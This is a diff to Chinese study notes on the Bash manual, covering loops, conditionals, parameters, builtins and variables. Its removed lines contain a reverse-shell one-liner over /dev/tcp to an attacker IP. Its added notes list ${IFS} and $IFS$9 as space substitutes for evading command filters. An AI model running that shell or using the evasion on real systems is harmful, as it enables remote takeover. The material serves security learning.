@@ -7,6 +7,127 @@
 
 ## 3. 基本 Shell 特性
 
+### 3.2.5 复合命令
+
+https://www.gnu.org/software/bash/manual/html_node/Compound-Commands.html
+
+复合命令是 `shell` 编程语言中的构造。每个构造以保留字或控制操作符开始，并以相应的保留字或操作符结束。
+
+在大多数情况下，复合命令描述中的命令列表可以用一个或多个换行符与命令的其余部分分隔，并且可以用换行符代替分号。
+
+```sh
+# 间隔 0.1s，逐行打印 ascii 艺术
+## 方式1：管道符传递标准输入
+# cat <<END | while read LINE; do echo "$LINE"; sleep 0.1; done 
+## 方式2：此处文档作为重定向符，放置在复合语句之后
+while read LINE; do echo "$LINE"; sleep 0.1; done <<END
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢠⣶⡄
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣠⡿⣿⡃
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣰⢿⣻⠇⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣰⣿⣿⠋⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣤⣶⣳⡽⠇⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⠏⢻⣿⡇⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⡰⠃⡴⠋⠉⠁⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⠞⢠⡞⠁⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⡰⢃⣴⠏⠁⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⠎⣠⣾⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⡔⢃⣴⠏⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⠊⣰⠟⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⣠⡾⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⣡⡾⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⠀⠀⣠⠞⣡⡾⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⠀⠀⣠⠞⣡⡾⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⠀⠀⠀⡠⢊⣠⠞⠉⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠀⠀⢀⡴⣊⡴⠛⠁⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+⠠⠶⠥⠾⠋⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
+
+END
+# https://emojicombos.com/katana
+```
+
+#### 3.2.5.1 循环结构
+
+使用 `break` 和 `continue` 内建命令（参见 [Bourne Shell 内建命令]）来控制循环执行。
+
+##### `while`
+
+`while` 命令的语法为：
+
+```bash
+while test-commands; do consequent-commands; done
+```
+
+只要 `test-commands` 的退出状态为零，就执行 `consequent-commands`。
+
+##### `for`
+
+`for` 命令的语法为：
+
+```bash
+for name [ [in words ...] ; ] do commands; done
+```
+
+展开 `words`（参见 [Shell 扩展]），然后对结果列表中的每个单词执行一次 `commands`，并将 `name` 绑定到当前单词。如果未出现 `in words`，则 `for` 命令会对每个已设置的位置参数执行一次 `commands`，就像指定了 `in "$@"` 一样（参见 [特殊参数]）。
+
+示例
+
+```sh
+# 间隔 0.1s 每次打印一个 `.`，共 10次
+# 展开 words 序列 {1..10}，但仅用来控制循环次数，name 与 word 未被使用
+for i in {1..10}
+do
+    echo -n "."
+    sleep 0.1
+done
+```
+
+#### 3.2.5.2 条件结构
+
+##### `[[…]]`
+
+表达式可以使用以下运算符组合，按优先级递减顺序列出：
+
+- `( expression )`  
+  返回 `expression` 的值。这可用于覆盖运算符的正常优先级。
+- `! expression`  
+  如果 `expression` 为假，则为真。
+- `expression1 && expression2`  
+  如果 `expression1` 和 `expression2` 都为真，则为真。
+- `expression1 || expression2`  
+  如果 `expression1` 或 `expression2` 为真，则为真。
+
+
+
+### 3.4 Shell 参数
+
+https://www.gnu.org/software/bash/manual/html_node/Shell-Parameters.html
+
+*参数*是存储值的实体。
+
+
+#### 3.4.1 位置参数
+
+https://www.gnu.org/software/bash/manual/html_node/Positional-Parameters.html
+
+`位置参数`是由一个或多个数字表示的参数，但不包括单个数字 `0`。位置参数在 shell 被调用时从 shell 的参数赋值，并且可以使用 `set` 内置命令重新赋值。位置参数 `N` 可以引用为 `${N}`，或者当 `N` 由单个数字组成时引用为 `$N`。
+
+当展开由多于一个数字组成的位置参数时，必须将其括在花括号中。如果没有花括号，`$` 后的数字只能指前九个位置参数之一（`$1`-`$9`）或特殊参数 `$0`）。
+
+> 当参数为空时，引用的都空，而非异常 `$IFS$9`
+
+#### 3.4.2 特殊参数
+
+https://www.gnu.org/software/bash/manual/html_node/Special-Parameters.html
+
+- `0`  
+  （`$0`）展开为 shell 或 shell 脚本的名称。
+
+### 3.5.3 Shell 参数扩展
+
+https://www.gnu.org/software/bash/manual/html_node/Shell-Parameter-Expansion.html
+
+`$` 字符会引入参数扩展、命令替换或算术扩展。要扩展的参数名或符号可以括在花括号中；花括号是可选的，但用于保护要扩展的变量，避免紧随其后的字符被解释为名称的一部分。例如，如果第一个位置参数的值为 `a`，则 `${11}` 扩展为第十一个位置参数的值，而 `$11` 扩展为 `a1`。
+
 ### 3.6 重定向
 
 https://www.gnu.org/software/bash/manual/html_node/Redirections.html
@@ -51,16 +172,6 @@ END
 
 - `/dev/udp/host/port`  
   如果 `host` 是有效主机名或 Internet 地址，且 `port` 是整数端口号或服务名，Bash 会尝试打开相应的 UDP 套接字。
-
-
-反向 shell
-
-```sh
-exec 196<>/dev/tcp/192.168.38.133/1331; sh <&196 >&196 2>&196
-```
-1. 打开到攻击者主机 `192.168.38.133:1331` 的 tcp 连接
-2. 重定向 tcp 连接的读写 fd 到 fd 196
-3. 将 shell 的 stdin/stdout/stderr 重定向到此 tcp 连接
 
 #### 3.6.1 重定向输入
 
@@ -168,7 +279,109 @@ Here 文档的一种变体，格式为：
 
 ## 4. Shell 内建命令
 
+### 4.1 Bourne Shell 内建命令
+
+https://www.gnu.org/software/bash/manual/html_node/Bourne-Shell-Builtins.html
+
+
+#### eval
+
+```sh
+eval [arguments]
+```
+
+`arguments` 会用空格分隔并拼接成一条命令。Bash 随后读取并执行该命令，并将其退出状态作为 `eval` 的退出状态返回。如果没有参数或只有空参数，返回状态为零。
+
+#### exec
+
+```sh
+exec [-cl] [-a name] [command [arguments]]
+```
+
+- 如果提供 `command`，它会替换 shell，而不创建新进程。`command` 不能是 shell 内建命令或函数。
+
+- `arguments` 成为 `command` 的参数。
+
+- 如果提供 `-l` 选项，shell 会在传递给 `command` 的第零个参数开头放置一个短横线。这就是 `login` 程序所做的。
+
+- `-c` 选项使 `command` 在空环境中执行。
+
+- 如果提供 `-a`，shell 将 `name` 作为第零个参数传递给 `command`。
+
+如果由于某种原因无法执行 `command`，非交互式 shell 会退出，除非启用 `execfail` shell 选项。在这种情况下，它返回非零状态。如果文件无法执行，交互式 shell 返回非零状态。如果 `exec` 失败，子 shell 无条件退出。
+
+如果未指定 `command`，可以使用重定向影响当前 shell 环境。如果没有重定向错误，返回状态为零；否则返回状态非零。
+
+#### exit
+
+```sh
+exit [n]
+```
+
+退出 shell，并向 shell 的父进程返回状态 `n`。如果省略 `n`，退出状态为最后执行命令的退出状态。shell 终止前会执行 `EXIT` 上的任何 trap。
+
+#### export
+
+```sh
+export [-fn] [-p] [name[=value]]
+```
+
+将每个 `name` 标记为要传递给后续执行命令的环境。如果提供 `-f` 选项，`name` 指 shell 函数；否则名称指 shell 变量。
+
+`-n` 选项表示取消导出每个名称：不再将其标记为导出。如果未提供 `name`，或仅提供 `-p` 选项，`export` 会在标准输出上显示所有已导出变量的名称列表。同时使用 `-p` 和 `-f` 会显示已导出的函数。`-p` 选项以可重用为输入的格式显示输出。
+
+`export` 允许在导出或取消导出变量的同时，通过在变量名后跟 `=value` 来设置变量的值。这会在修改导出属性的同时将变量值设置为 `value`。
+
+返回状态为零，除非提供无效选项、某个名称不是有效 shell 变量名，或 `-f` 与不是 shell 函数的名称一起提供。
+
+#### test, `[`
+
+```sh
+test expr
+```
+
+计算条件表达式 `expr` 并返回状态 0（真）或 1（假）。每个运算符和操作数必须是单独参数。表达式由 [Bash 条件表达式] 中描述的基本项组成。
+
+表达式可使用以下运算符组合，按优先级递减列出。求值取决于参数数量；见下文。当有五个或更多参数时，`test` 使用运算符优先级。
+
+- `! expr`  
+  如果 `expr` 为假，则为真。
+- `( expr )`  
+  返回 `expr` 的值。可用于覆盖正常运算符优先级。
+- `expr1 -a expr2`  
+  如果 `expr1` 和 `expr2` 都为真，则为真。
+- `expr1 -o expr2`  
+  如果 `expr1` 或 `expr2` 为真，则为真。
+
 ### 4.2 Bash 内建命令
+
+## 5. Shell 变量
+
+### 5.1 Bourne Shell 变量
+
+https://www.gnu.org/software/bash/manual/html_node/Bourne-Shell-Variables.html
+
+Bash 以与 Bourne shell 相同的方式使用某些 shell 变量。在某些情况下，Bash 会为变量分配默认值。
+
+- `CDPATH`  
+    以冒号分隔的目录列表，用作 `cd` 内建命令的搜索路径。
+
+- `HOME`  
+    当前用户的主目录；`cd` 内建命令的默认值。该变量的值也用于波浪号展开（见“波浪号展开”）。
+
+- `IFS`  
+    用于分隔字段的字符列表；当 shell 在展开过程中拆分单词时，以及 `read` 内建命令将行拆分为单词时使用。有关单词拆分的说明，请参阅“单词拆分”。
+    > 常见的替代空格混淆变量 
+    - `${IFS}`
+    - `$IFS$9`
+
+- `PATH`  
+    以冒号分隔的目录列表，shell 在其中查找命令。`PATH` 值中的零长度（空）目录名表示当前目录。空目录名可能表现为两个相邻冒号，或开头或结尾的冒号。默认路径取决于系统，由安装 `bash` 的管理员设置。常见值为 `"/usr/local/bin:/usr/local/sbin:/usr/bin:/usr/sbin:/bin:/sbin"`。
+    > 命令目录
+
+- `PS1`  
+    主提示符字符串。默认值为 `\s-\v\$ `。关于显示 `PS1` 前展开的转义序列完整列表，请参阅“控制提示符”。
+    > 即，终端的提示字符串 `hacker@dojo:~$`
 
 ## 6. bash 功能
 
@@ -199,6 +412,22 @@ bash [long-opt] -s [-abefhkmnptuvxdBCDHP] [-o option]
 - `-s`  
     如果存在此选项，或者在选项处理之后没有剩余参数，则 Bash 从标准输入读取命令。此选项允许在调用交互式 shell 时或通过管道读取输入时设置位置参数。
     > 将残留设置为参数，并不尝试执行
+
+### 6.4 Bash 条件表达式
+
+条件表达式由 `[[` 复合命令（参见 [条件结构]）以及 `test` 和 `[` 内建命令（参见 [Bourne Shell 内建命令]）使用。
+
+除非另有说明，操作文件的初等表达式遵循符号链接，并操作链接目标，而不是链接本身。
+
+- `-a file`  
+    若 `file` 存在则为真。
+
+- `-d file`  
+    若 `file` 存在且为目录则为真。
+
+- `-h file`  
+    若 `file` 存在且为符号链接则为真。
+    > 查看是否为符号链接
 
 ## 10. 安装 Bash
 
